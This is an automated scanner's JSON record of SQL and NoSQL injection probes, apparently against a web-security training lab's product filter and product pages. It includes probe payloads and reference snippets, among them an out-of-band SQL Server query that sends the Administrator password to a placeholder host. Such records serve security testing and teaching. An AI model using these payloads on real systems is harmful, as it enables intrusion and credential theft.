@@ -1,0 +1,649 @@
+{
+ "key": "sqli-union-text-column",
+ "family": "sql_injection",
+ "started_at": "2026-12-14T21:42:47+0700",
+ "instance": "https://0a5600f603ac9b4b80ee264900420073.web-security-academy.net",
+ "requests": [
+  {
+   "name": "bo_loc_danh_muc",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0a5600f603ac9b4b80ee264900420073.web-security-academy.net/filter?category=Accessories",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "session=[che]",
+      "Host": "0a5600f603ac9b4b80ee264900420073.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 5117,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:category:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "string"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 5213,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "Possible SQL Injection (server error after SQL payload)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.9,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #2 (single quote) on category (query): GET /filter?category=Accessories%27 → HTTP 500; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #4 (TRUE condition (string)) on category (query): GET /filter?category=Accessories%27+AND+%271%27%3D%271 → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #5 (FALSE condition (string)) on category (query): GET /filter?category=Accessories%27+AND+%271%27%3D%272 → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "query.category",
+          "description": "SQL payload [trailing-quote]: Accessories'"
+         },
+         {
+          "location": "response.status_code",
+          "description": "HTTP 500"
+         },
+         {
+          "location": "probe.control",
+          "description": "Control #3 (doubled quote '') returned HTTP 200 without an error, but the single quote produced no database error text; quote parity does not confirm injection here."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probe #4 (TRUE condition) returned the baseline page (HTTP 200, similarity 0.99); probe #5 (FALSE condition) returned a different page (HTTP 200, similarity 0.78). The injected condition decides the response."
+         }
+        ],
+        "explanation": "A single quote appended to category (query) produced a server error that the baseline does not show. Probe #4 (TRUE condition) returned the baseline page (HTTP 200, similarity 0.99); probe #5 (FALSE condition) returned a different page (HTTP 200, similarity 0.78). The injected condition decides the response.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       }
+      ],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 5,
+       "inputs": [
+        {
+         "input_id": "query:category:1",
+         "tested": true,
+         "reaction": "Confirmed: TRUE/FALSE pair (string context)"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /filter?category=Accessories",
+         "status_code": 200,
+         "length": 5117,
+         "response_time_ms": 1043,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:category:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "Accessories'",
+         "request_line": "GET /filter?category=Accessories%27",
+         "status_code": 500,
+         "length": 2572,
+         "response_time_ms": 1048,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.48)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:category:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_repair",
+         "payload": "''",
+         "sent_value": "Accessories''",
+         "request_line": "GET /filter?category=Accessories%27%27",
+         "status_code": 200,
+         "length": 4033,
+         "response_time_ms": 1028,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.78)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:category:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "Accessories' AND '1'='1",
+         "request_line": "GET /filter?category=Accessories%27+AND+%271%27%3D%271",
+         "status_code": 200,
+         "length": 5140,
+         "response_time_ms": 1018,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "query:category:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "Accessories' AND '1'='2",
+         "request_line": "GET /filter?category=Accessories%27+AND+%271%27%3D%272",
+         "status_code": 200,
+         "length": 4053,
+         "response_time_ms": 1042,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.78)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [
+       {
+        "logic_id": "sql_injection/error-based#trigger-conditions",
+        "category": "Error-based SQL injection (visible database errors): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 8.9134,
+        "mechanism": "A single quote in a parameter, cookie or header is followed by engine wording in the response: \"Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''\", PostgreSQL \"ERROR: syntax error at or near\" or \"unterminated quoted string\", MySQL \"You have an error in your SQL syntax\" or \"XPATH syntax error\", Oracle \"ORA-01756: quoted string not properly terminated\", SQL Server \"Unclosed quotation mark after the character string\" or \"Conversion failed when converting the varchar value\". A payload plus such a signature is reported as SQL Injection (error-based indicator). A payload followed only by HTTP 500, with no engine wording, is the weaker Possible SQL Injection (server error after SQL payload): the failing layer is not named."
+       },
+       {
+        "logic_id": "sql_injection/authentication-bypass#trigger-conditions",
+        "category": "SQL injection in a login query (authentication bypass): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection",
+        "score": 7.6514,
+        "mechanism": "The request goes to a login or authentication endpoint and its username or password field carries a quote followed by a comment or a boolean condition (payload kinds quote-comment and quote-boolean). The response shows a successful login without the right password: a redirect to an account page, a new session cookie, or a logged-in page. A failed attempt is as telling when the field is injectable: a single quote in the username answers HTTP 500 where a wrong password normally answers \"Invalid username or password\". With an error signature the analyzer reports SQL Injection (error-based indicator); with a bare 500, Possible SQL Injection (server error after SQL payload)."
+       },
+       {
+        "logic_id": "sql_injection/union-based#trigger-conditions",
+        "category": "UNION-based SQL injection: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/union-attacks",
+        "score": 7.0881,
+        "mechanism": "The application returns query results, for example a product list filtered by a category parameter, and the injection point is usually a quoted string in a WHERE clause. In the request the input carries UNION SELECT or ORDER BY syntax (payload kind union-select). A wrong column count is visible: \"The ORDER BY position number 3 is out of range of the number of items in the select list\", \"All queries combined using a UNION, INTERSECT or EXCEPT operator must have an equal number of expressions in their target lists\", or a type error such as \"Conversion failed when converting the varchar value 'a' to data type int\". A successful UNION answers 200 with a normal-looking page and no error text, so one request and response cannot show it; the analyzer reports SQL Injection (error-based indicator) or Possible SQL Injection (server error after SQL payload) only for the failing attempts."
+       },
+       {
+        "logic_id": "sql_injection/out-of-band#confirmation",
+        "category": "Out-of-band (OAST) SQL injection: Confirmation",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 4.8688,
+        "mechanism": "Generate a unique subdomain for each test, inject the lookup payload, then poll the interaction server for a DNS or HTTP request naming that subdomain. An interaction that arrives only after the payload was sent, and names its unique label, confirms the injection. To exfiltrate, concatenate a subquery into the host name, for example on SQL Server declare @p varchar(1024);set @p=(SELECT password FROM users WHERE username='Administrator');exec('master..xp_dirtree \"//'+@p+'.SUBDOMAIN/a\"'). Without a listener, record the input as untested for this class instead of reporting it clean."
+       },
+       {
+        "logic_id": "sql_injection/database-metadata#trigger-conditions",
+        "category": "Database fingerprinting and metadata extraction: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/examining-the-database",
+        "score": 3.5697,
+        "mechanism": "Any working channel can carry metadata: a UNION that prints it, an error that quotes it, or a blind condition that tests it character by character. In captured traffic the payload names @@version, version(), v$version, information_schema or all_tables. The response of a successful attempt contains a version banner, such as \"Microsoft SQL Server 2016 (SP2)\", or table names such as Products, Users and Feedback. Without the payload result, the engine can still be guessed from its error wording or from which syntax it accepts: || or + for concatenation, -- or # for comments, pg_sleep or SLEEP for delays."
+       }
+      ],
+      "knowledge_retriever": "bm25"
+     }
+    },
+    {
+     "family": "nosql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6416,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "Possible NoSQL Injection (server error after operator payload)",
+        "cwe": "CWE-943",
+        "severity": "medium",
+        "confidence": 0.4,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #2 (single quote) on category (query): GET /filter?category=Accessories%27 → HTTP 500; baseline HTTP 200."
+         },
+         {
+          "location": "query.category",
+          "description": "Injected input [syntax-breaker]: Accessories'"
+         },
+         {
+          "location": "response.status_code",
+          "description": "status 500"
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (JavaScript context, probes #3 and #4): the TRUE condition did not return the baseline page (HTTP 500, similarity 0.48)."
+         },
+         {
+          "location": "probe.control",
+          "description": "$ne/$eq operator pair (probes #5 and #6): the $ne operator did not return the baseline page (HTTP 200, similarity 0.51)."
+         }
+        ],
+        "explanation": "A single quote appended to category (query) produced a server error without database error text. The controls did not confirm injection: TRUE/FALSE pair (JavaScript context, probes #3 and #4): the TRUE condition did not return the baseline page (HTTP 500, similarity 0.48). $ne/$eq operator pair (probes #5 and #6): the $ne operator did not return the baseline page (HTTP 200, similarity 0.51). Verify manually before reporting.",
+        "recommendation": "Validate the type of every input before building queries (reject objects and arrays where a string is expected), strip or reject keys starting with '$', avoid $where/server-side JavaScript, and use the driver's typed query API (e.g. mongo-sanitize, express-mongo-sanitize, Mongoose strictQuery)."
+       }
+      ],
+      "probe": {
+       "family": "nosql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:category:1",
+         "tested": true,
+         "reaction": "Error on a single quote; controls did not confirm"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "nosql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /filter?category=Accessories",
+         "status_code": 200,
+         "length": 5117,
+         "response_time_ms": 1093,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:category:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "Accessories'",
+         "request_line": "GET /filter?category=Accessories%27",
+         "status_code": 500,
+         "length": 2572,
+         "response_time_ms": 1103,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.48)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:category:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "Accessories' && 1 && 'x",
+         "request_line": "GET /filter?category=Accessories%27+%26%26+1+%26%26+%27x",
+         "status_code": 500,
+         "length": 2572,
+         "response_time_ms": 1042,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.48)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:category:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "Accessories' && 0 && 'x",
+         "request_line": "GET /filter?category=Accessories%27+%26%26+0+%26%26+%27x",
+         "status_code": 500,
+         "length": 2572,
+         "response_time_ms": 1024,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.48)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:category:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_ne",
+         "payload": "[$ne]",
+         "sent_value": "category[$ne]=557485ae",
+         "request_line": "GET /filter?category%5B%24ne%5D=557485ae",
+         "status_code": 200,
+         "length": 9257,
+         "response_time_ms": 1102,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.51)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:category:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_eq",
+         "payload": "[$eq]",
+         "sent_value": "category[$eq]=557485ae",
+         "request_line": "GET /filter?category%5B%24eq%5D=557485ae",
+         "status_code": 200,
+         "length": 9257,
+         "response_time_ms": 1013,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.51)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [
+       {
+        "logic_id": "nosql_injection/operator-injection#trigger-conditions",
+        "category": "Query operator injection ($ne, $gt, $regex, $in, $exists): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/nosql-injection",
+        "score": 9.1915,
+        "mechanism": "The endpoint accepts a JSON body and uses its values in a filter, or the framework turns bracket notation into nested objects: PHP, and Express with the extended query parser, read username[$ne]=invalid as the same object. In the request an operator appears as a nested JSON key or inside brackets in a parameter name (kinds json-operator and bracket-operator). The response is accepted instead of rejected and usually differs from the one for a plain wrong value. Alone, an accepted operator is reported as NoSQL operator accepted (unverified); when the server fails with 5xx, as Possible NoSQL Injection (server error after operator payload). Query-builder APIs that document operators in filters[...] parameters are expected behaviour, not injection."
+       },
+       {
+        "logic_id": "nosql_injection/where-javascript-injection#trigger-conditions",
+        "category": "Syntax injection into $where and server-side JavaScript: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/nosql-injection",
+        "score": 6.0902,
+        "mechanism": "A value reaches a JavaScript string inside a query. A single quote then produces a syntax failure: HTTP 500 or an error mentioning SyntaxError, JSInterpreterFailure or \"unterminated string literal\", and a second quote does not repair it, unlike SQL. Fuzz strings such as '\"`{ ;$Foo} $Foo \\xYZ, or the single characters ' \" \\ ; { }, show which characters are processed. In captured traffic the input carries '||'1'=='1, ' && 0 && 'x, this.password or a sleep call (kinds js-boolean, js-logic, js-this-property, js-call). An accepted payload alone is NoSQL JavaScript injection payload accepted (unverified); with a database error it is NoSQL Injection (error-based indicator)."
+       },
+       {
+        "logic_id": "nosql_injection/error-disclosure#trigger-conditions",
+        "category": "NoSQL database errors and what they prove: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/nosql-injection",
+        "score": 5.0726,
+        "mechanism": "The response body contains driver or engine wording: MongoError or MongoServerError, \"unknown operator\", CastError: Cast to ... failed, BSONError, JSInterpreterFailure, or SyntaxError next to $where. If the request carried an operator, a JavaScript payload or a syntax-breaking character, the analyzer reports NoSQL Injection (error-based indicator). If the request was ordinary, it reports NoSQL database error disclosure with CWE-209, because nothing shows that input reached the query. A validation message written by the application, such as \"Missing parameter\", is not a database error and means the query never ran."
+       },
+       {
+        "logic_id": "nosql_injection/where-javascript-injection#confirmation",
+        "category": "Syntax injection into $where and server-side JavaScript: Confirmation",
+        "source_url": "https://portswigger.net/web-security/nosql-injection",
+        "score": 3.8178,
+        "mechanism": "Use a true and a false JavaScript condition that keep the string balanced: ' && 1 && 'x must return the baseline page and ' && 0 && 'x a different one. The pair shows that the injected expression is evaluated, without relying on any error text. '||'1'=='1 is the always-true override that returns every document; use it with care, because the same value in an update or delete would touch every document. A null byte after the quote, as in fizzy'%00, can make MongoDB ignore the rest of the condition and is confirmed by extra results. For timing, {\"$where\": \"sleep(5000)\"} delays the response by five seconds; measure the baseline several times first."
+       },
+       {
+        "logic_id": "nosql_injection/authentication-bypass#trigger-conditions",
+        "category": "Authentication bypass through a JSON login body: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/nosql-injection",
+        "score": 3.5388,
+        "mechanism": "The login endpoint accepts JSON, or a form whose bracket parameters become objects. The request holds an operator in the username or password field, and the response carries the signs of a successful login: a redirect away from the login page, a new session cookie, or a logged-in body, with no failure message. The analyzer reports this combination as NoSQL Injection (possible authentication bypass). A different failure message is a sign as well: \"Account locked\" in place of \"Invalid username or password\" shows that the operator matched an account. A response that still says the credentials are invalid means the operator did not match, not that it was ignored."
+       }
+      ],
+      "knowledge_retriever": "bm25"
+     }
+    }
+   ]
+  },
+  {
+   "name": "trang_san_pham",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0a5600f603ac9b4b80ee264900420073.web-security-academy.net/product?productId=1",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "session=[che]",
+      "Host": "0a5600f603ac9b4b80ee264900420073.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 4461,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6144,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4461,
+         "response_time_ms": 1053,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1079,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%271",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1047,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%272",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 972,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "GET /product?productId=1+AND+1%3D1",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 998,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "GET /product?productId=1+AND+1%3D2",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 970,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "nosql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6300,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "nosql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "nosql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4461,
+         "response_time_ms": 1184,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1031,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "1' && 1 && 'x",
+         "request_line": "GET /product?productId=1%27+%26%26+1+%26%26+%27x",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 940,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "1' && 0 && 'x",
+         "request_line": "GET /product?productId=1%27+%26%26+0+%26%26+%27x",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1083,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_ne",
+         "payload": "[$ne]",
+         "sent_value": "productId[$ne]=c373b473",
+         "request_line": "GET /product?productId%5B%24ne%5D=c373b473",
+         "status_code": 400,
+         "length": 30,
+         "response_time_ms": 1038,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_eq",
+         "payload": "[$eq]",
+         "sent_value": "productId[$eq]=c373b473",
+         "request_line": "GET /product?productId%5B%24eq%5D=c373b473",
+         "status_code": 400,
+         "length": 30,
+         "response_time_ms": 1000,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    }
+   ]
+  }
+ ],
+ "finished_at": "2026-12-14T21:43:16+0700",
+ "mode": "mac_dinh"
+}
